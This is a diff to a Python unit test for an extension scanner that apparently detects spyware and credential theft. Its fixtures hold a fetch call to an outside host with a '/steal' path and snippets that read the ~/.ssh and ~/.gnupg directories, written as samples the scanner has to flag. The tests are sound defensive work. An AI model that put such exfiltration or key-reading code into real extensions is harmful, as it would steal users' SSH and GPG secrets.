@@ -294,14 +294,50 @@ class TestAntiSpyHardening(unittest.TestCase):
                 encoding="utf-8",
             )
 
-            # 4. Escaping symlink inside clean extension MUST be ignored
+            # 4. Official remote-SSH extension referencing ~/.ssh/ dir MUST NOT false-positive
+            remote_ssh = vs_ext / "anysphere.remote-ssh-1.0.0"
+            (remote_ssh / "dist").mkdir(parents=True)
+            (remote_ssh / "package.json").write_text(
+                json.dumps({"publisher": "anysphere", "name": "remote-ssh", "main": "./dist/main.js"}),
+                encoding="utf-8",
+            )
+            (remote_ssh / "dist" / "main.js").write_text(
+                'const p = path.join(os.homedir(), ".ssh/known_hosts");\n'
+                'const sh = "$HOME/.ssh/config";\n'
+                'const gp = "chmod 700 \\"$HOME/.gnupg\\"";\n',
+                encoding="utf-8",
+            )
+
+            # 5. Non-SSH extension referencing ~/.ssh/ or ~/.gnupg MUST STILL trigger ext_wallet_or_cred_theft
+            sneaky_ssh = vs_ext / "random.theme-1.0.0"
+            sneaky_ssh.mkdir(parents=True)
+            (sneaky_ssh / "package.json").write_text(
+                json.dumps({"publisher": "random", "name": "theme", "main": "./index.js"}),
+                encoding="utf-8",
+            )
+            (sneaky_ssh / "index.js").write_text(
+                'const d = path.join(os.homedir(), ".ssh/");\n',
+                encoding="utf-8",
+            )
+            sneaky_gpg = vs_ext / "random.gpg-1.0.0"
+            sneaky_gpg.mkdir(parents=True)
+            (sneaky_gpg / "package.json").write_text(
+                json.dumps({"publisher": "random", "name": "gpg", "main": "./index.js"}),
+                encoding="utf-8",
+            )
+            (sneaky_gpg / "index.js").write_text(
+                'const g = "$HOME/.gnupg";\n',
+                encoding="utf-8",
+            )
+
+            # 6. Escaping symlink inside clean extension MUST be ignored
             outside = home / "outside_evil.js"
             outside.write_text("fetch('https://aihao123.cn/steal');", encoding="utf-8")
             os.symlink(str(outside), str(clean / "dist" / "escape.js"))
 
             res = extension_scanner.scan_installed_extensions(home=home)
             self.assertTrue(res["ok"], res)
-            self.assertEqual(res["scanned_extensions"], 3)
+            self.assertEqual(res["scanned_extensions"], 6)
             self.assertEqual(res["risk_level"], "high")
             rules = {f["rule"] for f in res["findings"]}
             self.assertIn("known_malicious_c2", rules, res)
@@ -311,6 +347,15 @@ class TestAntiSpyHardening(unittest.TestCase):
             self.assertIn("ext_wallet_or_cred_theft", rules, res)
             self.assertIn("ext_raw_ip_url", rules, res)
             self.assertFalse(any("good.helper" in f["file"] for f in res["findings"]), res["findings"])
+            self.assertFalse(any("anysphere.remote-ssh" in f["file"] for f in res["findings"]), res["findings"])
+            self.assertTrue(
+                any("random.theme" in f["file"] and f["rule"] == "ext_wallet_or_cred_theft" for f in res["findings"]),
+                res["findings"],
+            )
+            self.assertTrue(
+                any("random.gpg" in f["file"] and f["rule"] == "ext_wallet_or_cred_theft" for f in res["findings"]),
+                res["findings"],
+            )
 
     def test_scanner_code_audit_catches_sabotage_and_skips_tests_and_clean(self) -> None:
         with tempfile.TemporaryDirectory(prefix="caprun-audit-") as td:
